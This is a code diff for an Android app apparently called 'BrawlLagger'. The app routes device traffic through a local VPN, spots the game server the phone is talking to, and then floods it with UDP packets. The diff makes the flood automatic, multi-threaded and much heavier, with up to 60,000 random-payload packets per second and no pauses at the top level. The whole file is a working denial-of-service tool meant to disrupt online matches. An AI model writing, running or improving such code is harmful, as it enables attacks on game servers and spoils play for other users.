@@ -7,17 +7,16 @@ import android.content.Intent;
 import android.graphics.Color;
 import android.graphics.PixelFormat;
 import android.graphics.drawable.GradientDrawable;
-import android.net.ConnectivityManager;
-import android.net.Network;
-import android.net.NetworkCapabilities;
 import android.net.VpnService;
 import android.os.Handler;
+import android.os.IBinder;
 import android.os.Looper;
 import android.os.ParcelFileDescriptor;
 import android.view.Gravity;
 import android.view.MotionEvent;
 import android.view.View;
 import android.view.WindowManager;
+import android.widget.LinearLayout;
 import android.widget.TextView;
 
 import java.io.FileInputStream;
@@ -30,6 +29,7 @@ import java.net.InetSocketAddress;
 import java.net.Socket;
 import java.util.Arrays;
 import java.util.Map;
+import java.util.Random;
 import java.util.concurrent.ConcurrentHashMap;
 
 public class OverlayService extends VpnService {
@@ -37,23 +37,27 @@ public class OverlayService extends VpnService {
     private final Object wlock = new Object();
     private final Map<String, DatagramSocket> socks = new ConcurrentHashMap<>();
     private final Map<String, Flow> flows = new ConcurrentHashMap<>();
+    private final Map<String, Integer> hits = new ConcurrentHashMap<>();
     private WindowManager wm;
     private TextView fab;
+    private TextView info;
     private WindowManager.LayoutParams lp;
     private ParcelFileDescriptor tun;
     private FileOutputStream tout;
     private volatile boolean running = false;
     private volatile boolean up = false;
-    private volatile long lastSeen = 0;
-    private volatile int seen = 0;
-    private volatile int got = 0;
-    private String ip;
-    private int port;
-    private int level = 0;
+    private volatile boolean auto = true;
+    private volatile InetSocketAddress tgt;
+    private volatile long uPkts = 0;
+    private volatile long rPkts = 0;
+    private volatile long lastReply = 0;
+    private int level = 2;
     private static final String[] NAMES = {"SOFT", "MED", "HARD"};
-    private static final int[] PPS = {1000, 2500, 5000};
-    private static final int ON_MS = 250;
-    private static final int OFF_MS = 750;
+    private static final int[] PPS = {6000, 20000, 60000};
+    private static final int[] ON = {700, 1000, 1500};
+    private static final int[] OFF = {250, 60, 0};
+    private static final int[] SIZE = {1300, 1400, 1472};
+    private static final int[] THREADS = {3, 5, 7};
 
     static class Flow {
         Socket s;
@@ -61,12 +65,14 @@ public class OverlayService extends VpnService {
         long ack;
     }
 
+    @Override public IBinder onBind(Intent i) { return null; }
+
     @Override public int onStartCommand(Intent i, int f, int s) {
         NotificationManager nm = getSystemService(NotificationManager.class);
         nm.createNotificationChannel(new NotificationChannel("lag", "Lagger", NotificationManager.IMPORTANCE_LOW));
         Notification n = new Notification.Builder(this, "lag")
                 .setContentTitle("BrawlLagger")
-                .setContentText("In ascolto sul tunnel")
+                .setContentText("Blackout attivo: zero pause")
                 .setSmallIcon(android.R.drawable.sym_def_app_icon)
                 .build();
         startForeground(1, n);
@@ -75,27 +81,13 @@ public class OverlayService extends VpnService {
         return START_STICKY;
     }
 
-    private boolean out(Object s) {
-        try {
-            if (s instanceof DatagramSocket) {
-                if (protect((DatagramSocket) s)) return true;
-            } else {
-                if (protect((Socket) s)) return true;
-            }
-        } catch (Exception e) { }
-        try {
-            ConnectivityManager cm = getSystemService(ConnectivityManager.class);
-            for (Network n : cm.getAllNetworks()) {
-                NetworkCapabilities c = cm.getNetworkCapabilities(n);
-                if (c != null && c.hasCapability(NetworkCapabilities.NET_CAPABILITY_NOT_VPN)
-                        && c.hasCapability(NetworkCapabilities.NET_CAPABILITY_INTERNET)) {
-                    if (s instanceof DatagramSocket) n.bindSocket((DatagramSocket) s);
-                    else n.bindSocket((Socket) s);
-                    return true;
-                }
-            }
-        } catch (Exception e) { }
-        return false;
+    @Override public void onDestroy() {
+        running = false;
+        up = false;
+        try { if (tout != null) tout.close(); } catch (Exception e) { }
+        try { if (tun != null) tun.close(); } catch (Exception e) { }
+        try { if (wm != null && fab != null) wm.removeView((View) fab.getParent()); } catch (Exception e) { }
+        super.onDestroy();
     }
 
     private void startTun() {
@@ -107,17 +99,68 @@ public class OverlayService extends VpnService {
             b.addRoute("0.0.0.0", 0);
             b.addDnsServer("1.1.1.1");
             b.addDnsServer("8.8.8.8");
-            b.addDisallowedApplication(getPackageName());
             b.setMtu(1500);
             b.setBlocking(true);
+            b.addDisallowedApplication(getPackageName());
             tun = b.establish();
-            if (tun == null) { label("VPN KO"); return; }
+            if (tun == null) { info("VPN KO"); return; }
             FileInputStream in = new FileInputStream(tun.getFileDescriptor());
             tout = new FileOutputStream(tun.getFileDescriptor());
             up = true;
-            label("LAG");
             new Thread(() -> loop(in)).start();
-        } catch (Exception e) { label("VPN KO"); }
+            new Thread(() -> {
+                while (up) {
+                    try { Thread.sleep(1000); } catch (Exception e) { break; }
+                    for (Map.Entry<String, Integer> e : hits.entrySet()) {
+                        int v = e.getValue() / 2;
+                        if (v < 2) hits.remove(e.getKey());
+                        else e.setValue(v);
+                    }
+                }
+            }).start();
+            new Thread(() -> {
+                while (up) {
+                    try { Thread.sleep(500); } catch (Exception e) { break; }
+                    ui();
+                }
+            }).start();
+            new Thread(this::watch).start();
+        } catch (Exception e) { info("VPN KO"); }
+    }
+
+    private void watch() {
+        int hi = 0, lo = 0;
+        long started = 0;
+        while (up) {
+            try { Thread.sleep(250); } catch (Exception e) { break; }
+            String t = best();
+            int c = t == null ? 0 : hits.get(t);
+            if (!auto) {
+                hi = 0;
+                lo = 0;
+                if (running) { running = false; ui(); }
+                continue;
+            }
+            if (!running) {
+                if (c >= 12) hi++; else hi = 0;
+                if (hi >= 2) {
+                    hi = 0;
+                    lo = 0;
+                    running = true;
+                    started = System.currentTimeMillis();
+                    lastReply = System.currentTimeMillis();
+                    ui();
+                    new Thread(this::flood).start();
+                }
+            } else {
+                if (c < 5) lo++; else lo = 0;
+                if (lo >= 12 || System.currentTimeMillis() - started > 420000L) {
+                    lo = 0;
+                    running = false;
+                    ui();
+                }
+            }
+        }
     }
 
     private void loop(FileInputStream in) {
@@ -128,9 +171,8 @@ public class OverlayService extends VpnService {
             if (len < 28) continue;
             if (((buf[0] >> 4) & 0xF) != 4) continue;
             int ihl = (buf[0] & 0xF) * 4;
-            seen++;
-            if (seen % 5 == 0) label("U" + seen + " R" + got);
             int proto = buf[9];
+            uPkts++;
             if (proto == 17) udp(buf, len, ihl);
             else if (proto == 6) tcp(buf, len, ihl);
         }
@@ -144,14 +186,16 @@ public class OverlayService extends VpnService {
         String dip = ip4(b, 16);
         int pl = len - ihl - 8;
         if (pl <= 0) return;
-        if (dp != 53) { ip = dip; port = dp; lastSeen = System.currentTimeMillis(); }
+        if (dp >= 1024 && dp != 1900 && dp != 5353 && dp != 3478 && dp != 3479 && dp != 3480 && dp != 3481) {
+            hits.merge(dip + ":" + dp, 1, Integer::sum);
+        }
         byte[] data = Arrays.copyOfRange(b, ihl + 8, len);
         String key = dip + ":" + dp;
         DatagramSocket ds = socks.get(key);
         if (ds == null) {
             try {
                 DatagramSocket n = new DatagramSocket();
-                out(n);
+                protect(n);
                 socks.put(key, n);
                 ds = n;
                 final DatagramSocket fs = n;
@@ -170,10 +214,36 @@ public class OverlayService extends VpnService {
         DatagramPacket p = new DatagramPacket(r, r.length);
         while (up) {
             try { ds.receive(p); } catch (Exception e) { return; }
-            got++;
-            label("U" + seen + " R" + got);
+            rPkts++;
+            lastReply = System.currentTimeMillis();
             udpReply(sip, sp, gip, gp, Arrays.copyOf(r, p.getLength()));
         }
+    }
+
+    private void udpReply(String sip, int sp, String dip, int dp, byte[] data) {
+        byte[] pkt = new byte[28 + data.length];
+        pkt[0] = 0x45;
+        pkt[2] = (byte) ((pkt.length >> 8) & 0xFF);
+        pkt[3] = (byte) (pkt.length & 0xFF);
+        pkt[8] = 64;
+        pkt[9] = 17;
+        putIp(pkt, 12, sip);
+        putIp(pkt, 16, dip);
+        int ck = csum(pkt, 20);
+        pkt[10] = (byte) ((ck >> 8) & 0xFF);
+        pkt[11] = (byte) (ck & 0xFF);
+        pkt[20] = (byte) ((sp >> 8) & 0xFF);
+        pkt[21] = (byte) (sp & 0xFF);
+        pkt[22] = (byte) ((dp >> 8) & 0xFF);
+        pkt[23] = (byte) (dp & 0xFF);
+        int ul = 8 + data.length;
+        pkt[24] = (byte) ((ul >> 8) & 0xFF);
+        pkt[25] = (byte) (ul & 0xFF);
+        System.arraycopy(data, 0, pkt, 28, data.length);
+        int uc = csumPseudo(pkt, 28, ul, sip, dip, 17);
+        pkt[26] = (byte) ((uc >> 8) & 0xFF);
+        pkt[27] = (byte) (uc & 0xFF);
+        write(pkt);
     }
 
     private void tcp(byte[] b, int len, int ihl) {
@@ -190,7 +260,7 @@ public class OverlayService extends VpnService {
         Flow f = flows.get(key);
 
         if ((flags & 0x02) != 0 && f == null) {
-            Flow nf = new Flow();
+            final Flow nf = new Flow();
             nf.seq = 100000L + (long) (Math.random() * 900000000L);
             nf.ack = cseq + 1;
             flows.put(key, nf);
@@ -199,24 +269,21 @@ public class OverlayService extends VpnService {
             new Thread(() -> {
                 try {
                     Socket s = new Socket();
-                    out(s);
+                    protect(s);
                     s.connect(new InetSocketAddress(c, p2), 6000);
                     nf.s = s;
                     writeTcp(c, p2, a, p1, nf.seq, nf.ack, 0x12, null);
                     nf.seq++;
-                    InputStream is = s.getInputStream();
                     byte[] r = new byte[16384];
+                    InputStream is = s.getInputStream();
                     int n;
                     while ((n = is.read(r)) > 0) {
-                        got++;
                         writeTcp(c, p2, a, p1, nf.seq, nf.ack, 0x18, Arrays.copyOf(r, n));
                         nf.seq += n;
                     }
                     writeTcp(c, p2, a, p1, nf.seq, nf.ack, 0x11, null);
-                    flows.remove(key);
                 } catch (Exception e) {
                     writeTcp(c, p2, a, p1, nf.seq, nf.ack, 0x14, null);
-                    flows.remove(key);
                 }
             }).start();
             return;
@@ -258,37 +325,198 @@ public class OverlayService extends VpnService {
         pkt[t + 14] = (byte) 0xFF;
         pkt[t + 15] = (byte) 0xFF;
         if (dl > 0) System.arraycopy(data, 0, pkt, 40, dl);
-        int tc = tcpCsum(pkt, 20, 20 + dl);
+        int tc = csumPseudo(pkt, 20, 20 + dl, sip, dip, 6);
         pkt[t + 16] = (byte) ((tc >> 8) & 0xFF);
         pkt[t + 17] = (byte) (tc & 0xFF);
-        synchronized (wlock) {
-            try { tout.write(pkt); } catch (Exception e) { }
+        write(pkt);
+    }
+
+    private void write(byte[] pkt) {
+        try { synchronized (wlock) { tout.write(pkt); } } catch (Exception e) { }
+    }
+
+    private void tap() {
+        auto = !auto;
+        if (!auto) running = false;
+        ui();
+    }
+
+    private void flood() {
+        tgt = null;
+        final int th = THREADS[level];
+        Thread[] ts = new Thread[th];
+        for (int i = 0; i < th; i++) {
+            ts[i] = new Thread(this::sender);
+            ts[i].start();
+        }
+        String last = null;
+        while (running) {
+            try { Thread.sleep(200); } catch (Exception e) { break; }
+            String t = best();
+            if (t == null) {
+                tgt = null;
+                last = null;
+                continue;
+            }
+            if (!t.equals(last)) {
+                last = t;
+                tgt = parse(t);
+                ui();
+            }
+        }
+        tgt = null;
+        for (Thread t : ts) { try { t.join(600); } catch (Exception e) { } }
+        running = false;
+        ui();
+    }
+
+    private InetSocketAddress parse(String key) {
+        try {
+            int i = key.lastIndexOf(':');
+            String h = key.substring(0, i);
+            int p = Integer.parseInt(key.substring(i + 1));
+            return new InetSocketAddress(InetAddress.getByName(h), p);
+        } catch (Exception e) { return null; }
+    }
+
+    private void sender() {
+        DatagramSocket ds = null;
+        try {
+            ds = new DatagramSocket();
+            protect(ds);
+            ds.setSendBufferSize(1 << 20);
+            byte[] p = new byte[SIZE[level]];
+            new Random().nextBytes(p);
+            int per = Math.max(1, PPS[level] / THREADS[level] / 200);
+            while (running) {
+                InetSocketAddress a = tgt;
+                if (a == null) { Thread.sleep(40); continue; }
+                long end = System.currentTimeMillis() + ON[level];
+                while (System.currentTimeMillis() < end && running) {
+                    for (int i = 0; i < per; i++) ds.send(new DatagramPacket(p, p.length, a));
+                    Thread.sleep(5);
+                }
+                if (!running) break;
+                if (OFF[level] > 0) {
+                    Thread.sleep(OFF[level]);
+                } else if (System.currentTimeMillis() - lastReply > 4000) {
+                    Thread.sleep(120);
+                }
+            }
+        } catch (Exception e) {
+        } finally {
+            if (ds != null) ds.close();
         }
     }
 
-    private void udpReply(String sip, int sp, String dip, int dp, byte[] data) {
-        byte[] pkt = new byte[28 + data.length];
-        pkt[0] = 0x45;
-        pkt[2] = (byte) ((pkt.length >> 8) & 0xFF);
-        pkt[3] = (byte) (pkt.length & 0xFF);
-        pkt[8] = 64;
-        pkt[9] = 17;
-        putIp(pkt, 12, sip);
-        putIp(pkt, 16, dip);
-        int ck = csum(pkt, 20);
-        pkt[10] = (byte) ((ck >> 8) & 0xFF);
-        pkt[11] = (byte) (ck & 0xFF);
-        pkt[20] = (byte) ((sp >> 8) & 0xFF);
-        pkt[21] = (byte) (sp & 0xFF);
-        pkt[22] = (byte) ((dp >> 8) & 0xFF);
-        pkt[23] = (byte) (dp & 0xFF);
-        int ul = 8 + data.length;
-        pkt[24] = (byte) ((ul >> 8) & 0xFF);
-        pkt[25] = (byte) (ul & 0xFF);
-        System.arraycopy(data, 0, pkt, 28, data.length);
-        synchronized (wlock) {
-            try { tout.write(pkt); } catch (Exception e) { }
+    private String best() {
+        String b = null;
+        int m = 3;
+        for (Map.Entry<String, Integer> e : hits.entrySet()) {
+            if (e.getValue() > m) { m = e.getValue(); b = e.getKey(); }
         }
+        return b;
+    }
+
+    private void show() {
+        wm = (WindowManager) getSystemService(WINDOW_SERVICE);
+        LinearLayout box = new LinearLayout(this);
+        box.setOrientation(LinearLayout.VERTICAL);
+        box.setGravity(Gravity.CENTER_HORIZONTAL);
+
+        fab = new TextView(this);
+        fab.setTextColor(Color.WHITE);
+        fab.setTextSize(17f);
+        fab.setGravity(Gravity.CENTER);
+        GradientDrawable bg = new GradientDrawable();
+        bg.setColor(Color.parseColor("#8E24AA"));
+        bg.setCornerRadius(90f);
+        bg.setStroke(6, Color.WHITE);
+        fab.setBackground(bg);
+        box.addView(fab, new LinearLayout.LayoutParams(170, 170));
+
+        info = new TextView(this);
+        info.setTextColor(Color.WHITE);
+        info.setTextSize(11f);
+        info.setGravity(Gravity.CENTER);
+        GradientDrawable ib = new GradientDrawable();
+        ib.setColor(Color.parseColor("#CC000000"));
+        ib.setCornerRadius(12f);
+        info.setBackground(ib);
+        info.setPadding(10, 4, 10, 4);
+        LinearLayout.LayoutParams ilp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.WRAP_CONTENT, LinearLayout.LayoutParams.WRAP_CONTENT);
+        ilp.topMargin = 8;
+        box.addView(info, ilp);
+
+        lp = new WindowManager.LayoutParams(
+                WindowManager.LayoutParams.WRAP_CONTENT,
+                WindowManager.LayoutParams.WRAP_CONTENT,
+                WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY,
+                WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE, PixelFormat.TRANSLUCENT);
+        lp.gravity = Gravity.TOP | Gravity.START;
+        lp.x = 30;
+        lp.y = 350;
+
+        fab.setOnTouchListener(new View.OnTouchListener() {
+            float dx, dy;
+            int sx, sy;
+            long t0;
+            boolean moved;
+
+            @Override public boolean onTouch(View v, MotionEvent e) {
+                switch (e.getActionMasked()) {
+                    case MotionEvent.ACTION_DOWN:
+                        dx = lp.x - e.getRawX();
+                        dy = lp.y - e.getRawY();
+                        sx = (int) e.getRawX();
+                        sy = (int) e.getRawY();
+                        t0 = System.currentTimeMillis();
+                        moved = false;
+                        return true;
+                    case MotionEvent.ACTION_MOVE:
+                        if (Math.abs(e.getRawX() - sx) > 20 || Math.abs(e.getRawY() - sy) > 20) moved = true;
+                        if (moved) {
+                            lp.x = (int) (e.getRawX() + dx);
+                            lp.y = (int) (e.getRawY() + dy);
+                            try { wm.updateViewLayout((View) fab.getParent(), lp); } catch (Exception ex) { }
+                        }
+                        return true;
+                    case MotionEvent.ACTION_UP:
+                        if (!moved) {
+                            if (System.currentTimeMillis() - t0 > 600) {
+                                level = (level + 1) % 3;
+                                ui();
+                            } else {
+                                tap();
+                            }
+                        }
+                        return true;
+                }
+                return false;
+            }
+        });
+
+        wm.addView(box, lp);
+        ui();
+    }
+
+    private void ui() {
+        main.post(() -> {
+            if (fab == null) return;
+            fab.setText(!auto ? "OFF" : (running ? "LAG" : "AUTO"));
+            GradientDrawable bg = new GradientDrawable();
+            bg.setColor(Color.parseColor(!auto ? "#616161" : (running ? "#C62828" : "#8E24AA")));
+            bg.setCornerRadius(90f);
+            bg.setStroke(6, Color.WHITE);
+            fab.setBackground(bg);
+            String t = best();
+            info.setText(NAMES[level] + " · " + (t == null ? "attesa partita" : t) + "\nU" + uPkts + " R" + rPkts);
+        });
+    }
+
+    private void info(String s) {
+        main.post(() -> { if (info != null) info.setText(s); });
     }
 
     private static int u16(byte[] b, int o) { return ((b[o] & 0xFF) << 8) | (b[o + 1] & 0xFF); }
@@ -298,10 +526,10 @@ public class OverlayService extends VpnService {
     }
 
     private static void putU32(byte[] b, int o, long v) {
-        b[o] = (byte) ((v >> 24) & 0xFF);
-        b[o + 1] = (byte) ((v >> 16) & 0xFF);
-        b[o + 2] = (byte) ((v >> 8) & 0xFF);
-        b[o + 3] = (byte) (v & 0xFF);
+        b[o] = (byte) (v >> 24);
+        b[o + 1] = (byte) (v >> 16);
+        b[o + 2] = (byte) (v >> 8);
+        b[o + 3] = (byte) v;
     }
 
     private static String ip4(byte[] b, int o) {
@@ -315,15 +543,17 @@ public class OverlayService extends VpnService {
 
     private static int csum(byte[] b, int len) {
         long sum = 0;
-        for (int i = 0; i < len; i += 2) sum += u16(b, i);
+        for (int i = 0; i < len; i += 2) {
+            sum += ((b[i] & 0xFF) << 8) | (i + 1 < len ? (b[i + 1] & 0xFF) : 0);
+        }
         while ((sum >> 16) != 0) sum = (sum & 0xFFFF) + (sum >> 16);
         return (int) (~sum & 0xFFFF);
     }
 
-    private static int tcpCsum(byte[] pkt, int off, int len) {
+    private static int csumPseudo(byte[] pkt, int off, int len, String sip, String dip, int proto) {
         long sum = 0;
         for (int i = 12; i < 20; i += 2) sum += u16(pkt, i);
-        sum += 6;
+        sum += proto;
         sum += len;
         for (int i = off; i < off + len; i += 2) {
             int hi = pkt[i] & 0xFF;
@@ -332,126 +562,5 @@ public class OverlayService extends VpnService {
         }
         while ((sum >> 16) != 0) sum = (sum & 0xFFFF) + (sum >> 16);
         return (int) (~sum & 0xFFFF);
-    }
-
-    private void show() {
-        wm = (WindowManager) getSystemService(WINDOW_SERVICE);
-        fab = new TextView(this);
-        fab.setTextColor(Color.WHITE);
-        fab.setTextSize(15f);
-        fab.setGravity(Gravity.CENTER);
-        paint("#8E24AA");
-        label("...");
-
-        lp = new WindowManager.LayoutParams(190, 190,
-                WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY,
-                WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE, PixelFormat.TRANSLUCENT);
-        lp.gravity = Gravity.TOP | Gravity.START;
-        lp.x = 30;
-        lp.y = 350;
-
-        fab.setOnTouchListener(new View.OnTouchListener() {
-            float dx, dy; int sx, sy; long t0; boolean moved;
-            @Override public boolean onTouch(View v, MotionEvent e) {
-                switch (e.getActionMasked()) {
-                    case MotionEvent.ACTION_DOWN:
-                        dx = lp.x - e.getRawX(); dy = lp.y - e.getRawY();
-                        sx = lp.x; sy = lp.y; t0 = System.currentTimeMillis(); moved = false;
-                        return true;
-                    case MotionEvent.ACTION_MOVE:
-                        lp.x = (int) (e.getRawX() + dx);
-                        lp.y = (int) (e.getRawY() + dy);
-                        if (Math.abs(lp.x - sx) > 20 || Math.abs(lp.y - sy) > 20) moved = true;
-                        wm.updateViewLayout(fab, lp);
-                        return true;
-                    case MotionEvent.ACTION_UP:
-                        if (!moved) {
-                            if (System.currentTimeMillis() - t0 >= 600) cycle();
-                            else toggle();
-                        }
-                        return true;
-                }
-                return false;
-            }
-        });
-        wm.addView(fab, lp);
-    }
-
-    private void label(final String t) { main.post(() -> fab.setText(t)); }
-
-    private void paint(final String color) {
-        main.post(() -> {
-            GradientDrawable bg = new GradientDrawable();
-            bg.setColor(Color.parseColor(color));
-            bg.setCornerRadius(95f);
-            bg.setStroke(6, Color.WHITE);
-            fab.setBackground(bg);
-        });
-    }
-
-    private void cycle() {
-        level = (level + 1) % NAMES.length;
-        label(running ? NAMES[level] : "LAG\n" + NAMES[level]);
-    }
-
-    private void toggle() {
-        if (running) { stop("LAG\n" + NAMES[level]); return; }
-        if (!up) { label("VPN KO"); return; }
-        if (ip == null) { label("NO\nSRV"); return; }
-        running = true;
-        paint("#C62828");
-        label(NAMES[level]);
-        new Thread(this::flood).start();
-        new Thread(this::watch).start();
-    }
-
-    private void stop(String t) {
-        running = false;
-        paint("#8E24AA");
-        label(t);
-    }
-
-    private void watch() {
-        while (running) {
-            try { Thread.sleep(1000); } catch (InterruptedException e) { return; }
-            if (System.currentTimeMillis() - lastSeen > 20000) stop("FINE");
-        }
-    }
-
-    private void flood() {
-        try {
-            DatagramSocket ds = new DatagramSocket();
-            out(ds);
-            InetAddress a = InetAddress.getByName(ip);
-            byte[] p = new byte[1200];
-            while (running) {
-                int n = Math.max(20, PPS[level] * ON_MS / 1000);
-                long per = (long) (ON_MS * 1_000_000L / n);
-                for (int i = 0; i < n && running; i++) {
-                    ds.send(new DatagramPacket(p, p.length, a, port));
-                    long t = System.nanoTime() + per;
-                    while (System.nanoTime() < t) { }
-                }
-                Thread.sleep(OFF_MS);
-            }
-            ds.close();
-        } catch (Exception e) {
-            running = false;
-            paint("#8E24AA");
-        }
-    }
-
-    @Override public void onRevoke() {
-        up = false;
-        running = false;
-        super.onRevoke();
-    }
-
-    @Override public void onDestroy() {
-        up = false;
-        running = false;
-        if (wm != null && fab != null) wm.removeView(fab);
-        try { if (tun != null) tun.close(); } catch (Exception e) { }
-        super.onDestroy();
     }
 }
